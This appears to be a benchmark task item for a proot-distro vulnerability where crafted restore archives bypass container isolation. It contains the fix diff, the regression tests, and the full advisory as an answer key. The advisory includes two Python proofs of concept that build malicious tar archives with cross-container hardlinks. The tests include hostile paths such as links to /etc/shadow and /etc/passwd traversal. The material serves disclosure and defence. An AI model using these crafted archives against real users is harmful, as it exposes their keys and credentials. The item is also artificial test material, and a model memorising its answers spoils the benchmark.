@@ -1,0 +1,164 @@
+{
+  "id": "GHSA-7h3g-4w2f-fj2f",
+  "aliases": [
+    "CVE-2026-54727",
+    "PYSEC-2026-3607"
+  ],
+  "cwes": [
+    "CWE-668"
+  ],
+  "severity": "HIGH",
+  "package": "proot-distro",
+  "repo": {
+    "owner": "termux",
+    "name": "proot-distro",
+    "url": "https://github.com/termux/proot-distro"
+  },
+  "base_commit": "d6dff97aee4736e5940820c832866feb48c82428",
+  "fix_commit": "98aff324b7d8500ff75a8ca9ac087ee636be4716",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "proot_distro/commands/help/pages.py",
+    "proot_distro/commands/restore.py"
+  ],
+  "changed_test_files": [
+    "tests/security/test_restore_dest_path.py"
+  ],
+  "source_patch": "diff --git a/proot_distro/commands/help/pages.py b/proot_distro/commands/help/pages.py\nindex c4dbcb1..05ca14c 100644\n--- a/proot_distro/commands/help/pages.py\n+++ b/proot_distro/commands/help/pages.py\n@@ -621,6 +621,9 @@ HELP_PAGES = {\n                     \"file header. Supported: gzip, bzip2, xz, \"\n                     \"uncompressed tar. Applies to both file and \"\n                     \"stdin input.\"\n+                    \"\\n\\n\"\n+                    \"Only one container is restored per archive. An \"\n+                    \"archive holding more than one container is rejected.\"\n                 ),\n             },\n         ],\ndiff --git a/proot_distro/commands/restore.py b/proot_distro/commands/restore.py\nindex eace389..201da2b 100644\n--- a/proot_distro/commands/restore.py\n+++ b/proot_distro/commands/restore.py\n@@ -20,6 +20,8 @@\n \n # Architecture: Extracts a proot container backup from a TAR archive.\n # Expected archive structure: <name>/manifest.json + <name>/rootfs/*.\n+# Exactly one container is restored per archive (all `backup` ever\n+# writes); a member naming a second container is rejected.\n # Legacy archives with installed-rootfs/<name> layout are also accepted:\n # contents are re-rooted to containers/<name>/rootfs/. Archives with no\n # subdirectory are rejected. Compression is auto-detected via tarfile r|*\n@@ -218,7 +220,14 @@ def _safe_dest(container_name: str, dest: str, *, follow_final: bool = False):\n \n \n def command_restore(args) -> None:\n-    \"\"\"Reinstate one or more containers from a tar backup.\"\"\"\n+    \"\"\"Reinstate a single container from a tar backup.\n+\n+    An archive is expected to hold exactly one container (this is all\n+    `backup` ever produces). The first valid member fixes the target;\n+    any member naming a different container makes the restore ambiguous\n+    and is rejected, so a hand-crafted or legacy multi-container archive\n+    can never silently overwrite more than the user asked for.\n+    \"\"\"\n     archive = getattr(args, \"archive\", None)\n     verbose = getattr(args, \"verbose\", False)\n \n@@ -247,7 +256,6 @@ def command_restore(args) -> None:\n     done_size = 0\n     total_size = 0\n     counter = None\n-    cleared: set = set()\n \n     def _on_entry(member_size: int, member_name: str) -> None:\n         nonlocal done_size\n@@ -268,9 +276,13 @@ def command_restore(args) -> None:\n         return len(parts) == 1 and not name.endswith('/')\n \n     raw_fh = None\n-    # Per-container exclusive locks acquired lazily on first member encounter,\n-    # before any modification to that container's rootfs.\n-    pending_locks: dict = {}\n+    # Restore targets exactly one container. The first valid member fixes\n+    # the name; its exclusive lock is acquired lazily on that first sighting,\n+    # before any modification to the container's rootfs. A member naming a\n+    # different container is rejected (see the loop below).\n+    restore_name = None\n+    lock = None\n+    cleared = False\n     # Dirs whose archived mode lacks owner rwx: temporarily widened so we\n     # can write into them, with the final chmod deferred until extraction\n     # finishes. Applied in reverse insertion order so children are sealed\n@@ -303,10 +315,14 @@ def command_restore(args) -> None:\n                 if container_name is None:\n                     continue\n \n-                # Acquire exclusive lock for this container before\n-                # touching it. Restore archives are streamed so we can't\n-                # pre-scan the names; lock lazily on first sighting.\n-                if container_name not in pending_locks:\n+                # Only one container may be restored per archive. The first\n+                # valid member fixes the target and acquires its exclusive\n+                # lock; a member naming a different container is rejected so a\n+                # multi-container archive can't overwrite more than the user\n+                # asked for. Archives are streamed, so this is detected on the\n+                # fly rather than by pre-scanning the member names.\n+                if restore_name is None:\n+                    restore_name = container_name\n                     lock = ContainerLock(\n                         container_name, exclusive=True, command=\"restore\"\n                     )\n@@ -316,12 +332,18 @@ def command_restore(args) -> None:\n                         log_error(f\"Cannot restore: container \"\n                                   f\"'{container_name}' is busy{hint}.\")\n                         sys.exit(1)\n-                    pending_locks[container_name] = lock\n+                elif container_name != restore_name:\n+                    clear_bar()\n+                    log_error(f\"Cannot restore: archive contains more than \"\n+                              f\"one container ('{restore_name}' and \"\n+                              f\"'{container_name}'). Restore handles a single \"\n+                              f\"container at a time.\")\n+                    sys.exit(1)\n \n-                # On the first entry for a given container's rootfs, clear it.\n-                if container_name not in cleared:\n-                    _clear_existing_rootfs(container_name)\n-                    cleared.add(container_name)\n+                # On the first entry for the container's rootfs, clear it.\n+                if not cleared:\n+                    _clear_existing_rootfs(restore_name)\n+                    cleared = True\n \n                 # Resolve the parent through any symlink planted by an\n                 # earlier member, clamped inside this container's dir, so\n@@ -359,7 +381,10 @@ def command_restore(args) -> None:\n                     # links on the host fs would share inodes across what the\n                     # guest treats as independent files.\n                     link_container, link_src = _dest_path(member.linkname)\n-                    if link_src is None:\n+                    if link_src is None or link_container != restore_name:\n+                        # Skip a linkname that resolves nowhere or points at\n+                        # a different container — it must not read out of an\n+                        # unrelated container's rootfs.\n                         continue\n                     # Clamp the read source inside the container too, so a\n                     # linkname routed through a planted symlink can't copy\n@@ -434,5 +459,5 @@ def command_restore(args) -> None:\n     finally:\n         if raw_fh is not None:\n             raw_fh.close()\n-        for lock in pending_locks.values():\n+        if lock is not None:\n             lock.release()\n",
+  "test_patch": "diff --git a/tests/security/test_restore_dest_path.py b/tests/security/test_restore_dest_path.py\nindex d6ff5de..67a6d65 100644\n--- a/tests/security/test_restore_dest_path.py\n+++ b/tests/security/test_restore_dest_path.py\n@@ -89,7 +89,10 @@ def test_restore_hostile_archive_contained(tmp_path):\n         {\"name\": \"box/rootfs/etc/hostname\", \"type\": \"file\", \"data\": b\"guest\"},\n         {\"name\": \"box/rootfs/bad\", \"type\": \"hardlink\",\n          \"linkname\": \"../../../../etc/shadow\"},\n-        {\"name\": \"/abs/evil\", \"type\": \"file\", \"data\": b\"P\"},\n+        # Absolute-looking member must be re-rooted under the same container,\n+        # never escape onto the host. (A second container name would be\n+        # rejected outright — see test_restore_multiple_containers_rejected.)\n+        {\"name\": \"/box/evil\", \"type\": \"file\", \"data\": b\"P\"},\n     ])\n \n     # The good container was created inside the sandbox.\n@@ -98,11 +101,26 @@ def test_restore_hostile_archive_contained(tmp_path):\n     )\n     # The hostile hard link was not materialised from the host.\n     assert not os.path.exists(os.path.join(container_rootfs(\"box\"), \"bad\"))\n+    # The absolute member landed inside the container, not on the host.\n+    assert os.path.exists(os.path.join(container_rootfs(\"box\"), \"evil\"))\n     # Nothing escaped to the host.\n     assert sentinel.read_text() == \"SECRET\"\n     assert not os.path.exists(os.path.join(os.path.dirname(str(tmp_path)), \"escape\"))\n \n \n+def test_restore_multiple_containers_rejected(tmp_path):\n+    # An archive holding members for two distinct containers must be\n+    # refused: restore handles a single container at a time.\n+    with pytest.raises(SystemExit) as exc:\n+        _run_restore(tmp_path, [\n+            {\"name\": \"box/rootfs/etc/hostname\", \"type\": \"file\", \"data\": b\"a\"},\n+            {\"name\": \"other/rootfs/etc/hostname\", \"type\": \"file\", \"data\": b\"b\"},\n+        ])\n+    assert exc.value.code == 1\n+    # The second container was never created.\n+    assert not os.path.exists(container_dir(\"other\"))\n+\n+\n def test_restore_bare_root_archive_rejected(tmp_path):\n     from _builders import make_tar\n     arc = tmp_path / \"bad.tar\"\n",
+  "summary": "proot-distro has a Container Isolation Bypass via Crafted Restore Archive",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `proot-distro` has a security vulnerability (CWE-668). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.security.test_restore_dest_path::test_restore_multiple_containers_rejected"
+  ],
+  "p2p_tests": [
+    "tests.security.test_restore_dest_path::test_bare_single_component_skipped",
+    "tests.security.test_restore_dest_path::test_invalid_container_name_skipped[../x/rootfs/y]",
+    "tests.security.test_restore_dest_path::test_invalid_container_name_skipped[..]",
+    "tests.security.test_restore_dest_path::test_invalid_container_name_skipped[foo bar/rootfs/x]",
+    "tests.security.test_restore_dest_path::test_leading_slash_stays_within_containers_dir",
+    "tests.security.test_restore_dest_path::test_legacy_format_rerooted",
+    "tests.security.test_restore_dest_path::test_new_format_manifest_member",
+    "tests.security.test_restore_dest_path::test_new_format_rootfs_member",
+    "tests.security.test_restore_dest_path::test_new_format_rootfs_root",
+    "tests.security.test_restore_dest_path::test_restore_bare_root_archive_rejected",
+    "tests.security.test_restore_dest_path::test_restore_hostile_archive_contained",
+    "tests.security.test_restore_dest_path::test_traversal_and_empty_skipped[../evil/x]",
+    "tests.security.test_restore_dest_path::test_traversal_and_empty_skipped[./]",
+    "tests.security.test_restore_dest_path::test_traversal_and_empty_skipped[]",
+    "tests.security.test_restore_dest_path::test_traversal_and_empty_skipped[a/../../b]",
+    "tests.security.test_restore_dest_path::test_traversal_and_empty_skipped[ubuntu/../../etc/passwd]"
+  ],
+  "test_files": [
+    "tests/security/test_restore_dest_path.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 16,
+  "n_after_pass": 17,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3",
+    "wheel==0.45.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-7h3g-4w2f-fj2f",
+      "summary": "proot-distro has a Container Isolation Bypass via Crafted Restore Archive",
+      "details": "## Affected Component\n\n- **Package:** proot-distro\n- **Affected command:** `restore`\n- **Attack surface:** Host-side Termux CLI processing a user-supplied backup archive\n- **Vulnerability type:** Container Isolation Bypass / Cross-Container Read and Write\n\n---\n\n## Affected Versions\n\n| Component | Version |\n|---|---|\n| proot-distro | 5.1.5 (confirmed affected) |\n| Test distro | Alpine Linux |\n| Architecture | aarch64 |\n| Device | Samsung Galaxy A23 |\n| Package source | https://packages-cf.termux.dev/apt/termux-main stable/main aarch64 |\n\n---\n\n## Summary\n\nWhen restoring a crafted backup archive, `proot-distro restore` accepts hardlink entries whose source path references a different installed container.\n\nThe restore logic resolves the hardlink source from the archive's `linkname` field and copies the referenced file into the container identified by the archive entry.\n\nAlthough path traversal protections correctly keep the source path inside the proot-distro containers directory, no validation ensures that the hardlink source container matches the destination container.\n\nAs a result, a malicious backup archive can copy files between otherwise isolated containers, enabling both cross-container disclosure and cross-container file injection.\n\n---\n\n## Proof of Concept #1 — Cross-Container File Disclosure\n\nAll testing was performed using self-owned containers and harmless marker data only.\n\n### Step 1 — Create a victim container and marker file\n\n```bash\nproot-distro install alpine --name victim\n\nproot-distro login victim -- sh -lc '\nmkdir -p /root\nprintf \"PROOF-12345\\n\" > /root/proof.txt\n'\n```\n\nVerification:\n\n```\nproot-distro login victim -- cat /root/proof.txt\n\nPROOF-12345\n```\n\n---\n\n### Step 2 — Create an attacker container\n\n```bash\nproot-distro install alpine --name attacker\n```\n\n---\n\n### Step 3 — Build a crafted archive\n\n```python\npython3 -c '\nimport tarfile\n\ntf = tarfile.open(\"malicious.tar\", \"w\")\n\nd = tarfile.TarInfo(\"attacker/rootfs/exfil\")\nd.type = tarfile.DIRTYPE\nd.mode = 0o755\ntf.addfile(d)\n\nh = tarfile.TarInfo(\"attacker/rootfs/exfil/stolen_key\")\nh.type = tarfile.LNKTYPE\nh.linkname = \"victim/rootfs/root/proof.txt\"\nh.mode = 0o600\ntf.addfile(h)\n\ntf.close()\n'\n```\n\n---\n\n### Step 4 — Restore the crafted archive\n\n```bash\nproot-distro restore ./malicious.tar\n```\n\n---\n\n### Step 5 — Read the copied file from the attacker container\n\n```bash\nproot-distro run attacker -- cat /exfil/stolen_key\n```\n\nObserved output:\n\n```\nPROOF-12345\n```\n\nThis demonstrates that data originating from the victim container was copied into the attacker container solely through a crafted restore archive.\n\n---\n\n## Proof of Concept #2 — Cross-Container File Injection\n\n### Step 1 — Create attacker-controlled source data\n\n```bash\nproot-distro install alpine --name attacker\n\nproot-distro login attacker -- sh -lc '\nmkdir -p /root\nprintf \"ATTACKER_DATA\\n\" > /root/source.txt\n'\n```\n\n---\n\n### Step 2 — Create a victim container\n\n```bash\nproot-distro install alpine --name victim\n```\n\n---\n\n### Step 3 — Build a crafted archive\n\n```python\npython3 -c '\nimport tarfile\n\ntf = tarfile.open(\"write_test.tar\", \"w\")\n\nh = tarfile.TarInfo(\n    \"victim/rootfs/root/copied_from_attacker.txt\"\n)\n\nh.type = tarfile.LNKTYPE\nh.linkname = \"attacker/rootfs/root/source.txt\"\nh.mode = 0o600\n\ntf.addfile(h)\ntf.close()\n'\n```\n\n---\n\n### Step 4 — Restore the crafted archive\n\n```bash\nproot-distro restore ./write_test.tar\n```\n\n---\n\n### Step 5 — Verify file injection into the victim container\n\n```bash\ncat \"$PREFIX/var/lib/proot-distro/containers/victim/rootfs/root/copied_from_attacker.txt\"\n```\n\nObserved output:\n\n```\nATTACKER_DATA\n```\n\nThis demonstrates that attacker-controlled data can be copied into a different installed container solely through a crafted restore archive.\n\n---\n\n## Impact\n\nAn attacker who can convince a user to restore a crafted backup archive can bypass the expected isolation boundary between installed proot-distro containers.\n\nObserved impacts include:\n\n- Disclosure of files from other installed containers.\n- Injection of attacker-controlled files into other installed containers.\n- Exposure of SSH private keys.\n- Exposure of API credentials.\n- Exposure of configuration files containing secrets.\n- Exposure of application databases stored inside container rootfs directories.\n\nThe issue does not escape the proot-distro containers directory but allows archive-controlled movement of data across otherwise isolated containers.\n\n---\n\n## Root Cause\n\nDuring hardlink processing, the restore implementation resolves the source container from the archive's `linkname` field.\n\nThe resolved path is validated to remain inside a container directory, but the implementation does not verify that the hardlink source container is the same container currently being restored.\n\nAs a result, archive-controlled metadata determines which installed container is used as the source of the copy operation.\n\n---\n\n## Proposed Fix\n\n```python\nlink_container, link_src = _dest_path(member.linkname)\n\nif link_src is None:\n    continue\n\nif link_container != container_name:\n    continue\n\nlink_src = _safe_dest(\n    link_container,\n    link_src,\n    follow_final=True\n)\n```\n\nThis preserves existing path traversal protections while restoring the expected isolation boundary between containers.\n\n---\n\n## Additional Notes\n\n- Issue reproduced on the official Termux package repository.\n- No root access was used.\n- No third-party data was accessed.\n- Testing used only self-owned containers and harmless marker data.\n- Cross-container disclosure reproduced using the marker value `PROOF-12345`.\n- Cross-container file injection reproduced using the marker value `ATTACKER_DATA`.",
+      "aliases": [
+        "CVE-2026-54727",
+        "PYSEC-2026-3607"
+      ],
+      "published": "2026-07-29T16:42:11Z",
+      "modified": "2026-08-04T14:40:59.050956426Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-668"
+      ],
+      "affected": [
+        {
+          "package": "proot-distro",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "5.1.6"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/termux/proot-distro/security/advisories/GHSA-7h3g-4w2f-fj2f"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/termux/proot-distro/commit/98aff324b7d8500ff75a8ca9ac087ee636be4716"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/termux/proot-distro"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/termux/proot-distro/releases/tag/v5.1.6"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-7h3g-4w2f-fj2f",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "98aff324b7d8500ff75a8ca9ac087ee636be4716",
+      "authored_at": "2026-06-09T07:59:55Z",
+      "committed_at": "2026-06-09T07:59:55Z",
+      "message": "restore: refuse archives containing more than one container\n\n`restore` derived the container name per-member and tracked them in a\ndict/set, so an archive with members for several distinct names would\nlock, clear, and restore all of them. `backup` only ever writes a single\ncontainer, so such archives are only hand-crafted or legacy and silently\noverwrite more than the user asked for.\n\nFix the first valid member as the sole target and reject any member that\nnames a different container. Also clamp a hardlink's source to that\ntarget so a crafted linkname can't read out of an unrelated container.",
+      "url": "https://github.com/termux/proot-distro/commit/98aff324b7d8500ff75a8ca9ac087ee636be4716"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T22:36:00+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
